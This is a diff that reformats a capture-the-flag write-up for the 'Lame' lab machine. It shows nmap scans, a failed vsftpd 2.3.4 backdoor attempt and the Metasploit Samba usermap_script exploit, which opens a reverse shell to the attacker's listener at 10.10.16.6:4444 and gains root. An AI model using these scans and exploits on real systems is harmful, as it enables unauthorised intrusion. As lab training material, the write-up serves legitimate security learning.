@@ -1,7 +1,7 @@
 Lame rated as EASY and categorized as a Linux machine.
 
-> I Always start with my NMAP scans. The 1st goes fairly quickly, the 2nd goes more in-depth. I write the results out to a file for easier reviewing.
-> > NMAP Scan 1
+1. I Always start with my NMAP scans. The 1st goes fairly quickly, the 2nd goes more in-depth. I write the results out to a file for easier reviewing.
+1. NMAP Scan 1
 	└─$ `sudo nmap -n -sTV -Pn -F -T5 10.10.10.3 -A -oN /home/kali/Desktop/lame.results`
 	Starting Nmap 7.94SVN ( https://nmap.org/ ) at 2024-04-08 18:12 PDT
 	Nmap scan report for 10.10.10.3
@@ -58,7 +58,7 @@ Lame rated as EASY and categorized as a Linux machine.
 	OS and Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
 	Nmap done: 1 IP address (1 host up) scanned in 61.81 seconds
 	             
-> > NMAP Scan 2
+1. NMAP Scan 2
 	└─$ `sudo nmap -n -sSV -open -Pn -p- -T4 10.10.10.3 -A -oN /home/kali/Desktop/lame.results -append-output`
 	Starting Nmap 7.94SVN ( https://nmap.org/ ) at 2024-04-08 18:14 PDT
 	Nmap scan report for 10.10.10.3
@@ -117,17 +117,17 @@ Lame rated as EASY and categorized as a Linux machine.
 	OS and Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
 	Nmap done: 1 IP address (1 host up) scanned in 188.40 seconds
 	
-> It looks like the target has both VSFTP v 2.3.4 & Samba running on it. I'll start out with Metasploit
-> > VSFTP 2.3.4
-> > > Tried metasploit module:
+1. It looks like the target has both VSFTP v 2.3.4 & Samba running on it. I'll start out with Metasploit
+1. 1. VSFTP 2.3.4
+1. 1. 1. Tried metasploit module:
 			msf6 exploit(unix/ftp/vsftpd_234_backdoor) > run
 			[*] 10.10.10.3:21 - Banner: 220 (vsFTPd 2.3.4)
 			[*] 10.10.10.3:21 - USER: 331 Please specify the password.
 			password
 			[*] Exploit completed, but no session was created.
 			i. **No Love**
-> > SAMBA
-> > > Trying metasploit module for Samba
+1. 1. SAMBA
+1. 1. 1. Trying metasploit module for Samba
 		msf6 exploit(multi/samba/usermap_script) > options
 		
 		Module options (exploit/multi/samba/usermap_script):
@@ -161,8 +161,8 @@ Lame rated as EASY and categorized as a Linux machine.
 		[*] Started reverse TCP handler on 10.10.16.6:4444 
 		[*] Command shell session 1 opened (10.10.16.6:4444 -> 10.10.10.3:51203) at 2024-04-08 20:00:34 -0700
 		
-> whoami
-> > root
+1. whoami
+1. 1. root
 		b. python -c 'import pty;pty.spawn("/bin/bash")'         
 		root@lame:/# 
 		c. cat /root/root.txt 
